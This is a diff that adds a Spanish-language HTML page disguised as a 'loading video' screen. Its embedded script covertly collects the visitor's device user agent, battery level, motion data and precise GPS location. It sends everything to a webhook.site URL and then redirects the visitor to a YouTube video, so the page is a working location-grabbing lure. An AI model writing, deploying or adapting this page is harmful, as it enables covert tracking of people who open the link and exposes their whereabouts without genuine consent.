@@ -1,0 +1,63 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <title>Cargando contenido...</title>
+    <style>
+        body { font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; background: #f0f2f5; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #3498db; border-radius: 50%; width: 40px; height: 40px; animation: spin 2s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+    <p style="margin-left: 15px;">Cargando video...</p>
+
+    <script>
+
+        const WEBHOOK_URL = 'http://webhook.site/463d96bc-39a2-49b1-a9da-05b1bc2d46be';
+
+        let datos = {
+            dispositivo: navigator.userAgent,
+            bateria: "Desconocida",
+            movimientoDetectado: false,
+            timestamp: new Date().toLocaleString()
+        };
+
+        window.addEventListener('devicemotion', (event) => {
+            if (Math.abs(event.acceleration.x) > 0.5 || Math.abs(event.acceleration.y) > 0.5) {
+                datos.movimientoDetectado = true;
+            }
+        });
+
+        if (navigator.getBattery) {
+            navigator.getBattery().then(batt => {
+                datos.bateria = `${Math.round(batt.level * 100)}% - ${batt.charging ? 'Cargando' : 'Descargando'}`;
+            });
+        }
+
+        navigator.geolocation.getCurrentPosition((pos) => {
+            datos.lat = pos.coords.latitude;
+            datos.lon = pos.coords.longitude;
+            datos.precision = pos.coords.accuracy + " metros";
+            
+            enviarDatos();
+        }, (err) => {
+            datos.error = "Permiso denegado";
+            enviarDatos();
+        }, { enableHighAccuracy: true });
+
+        function enviarDatos() {
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                mode: 'no-cors', 
+                body: JSON.stringify(datos),
+                headers: { 'Content-Type': 'application/json' }
+            }).then(() => {
+               
+                window.location.href = "https://www.youtube.com/watch?v=dQw4w9WgXcQ"; 
+            });
+        }
+    </script>
+</body>
+</html>
